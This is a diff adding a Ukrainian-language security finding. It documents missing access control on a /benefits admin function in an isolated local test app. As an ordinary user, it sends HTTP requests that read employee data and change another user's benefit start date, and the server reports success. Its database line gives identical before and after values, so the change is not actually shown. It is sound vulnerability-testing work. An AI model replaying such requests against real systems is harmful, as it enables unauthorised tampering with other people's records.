@@ -1,0 +1,31 @@
+V-04. Відсутній контроль доступу до /benefits (функція адміністратора)
+Ціль: http://127.0.0.1:4000 (власний ізольований стенд)
+Час: 2026-12-10T15:08:14.014Z
+
+Сесія належить звичайному працівнику user1 (isAdmin відсутній).
+
+Запит 1:
+GET /benefits HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3ATlMqs-…
+
+Відповідь 1:
+HTTP/1.1 200
+
+<td>John</td>
+<td>Will</td>
+
+Запит 2:
+POST /benefits HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3ATlMqs-…
+Content-Type: application/x-www-form-urlencoded
+
+userId=3&benefitStartDate=2099-12-31
+
+Відповідь 2:
+HTTP/1.1 200
+
+Benefits updated successfully.
+
+БД users._id=3: benefitStartDate до = 2099-12-31, після = 2099-12-31
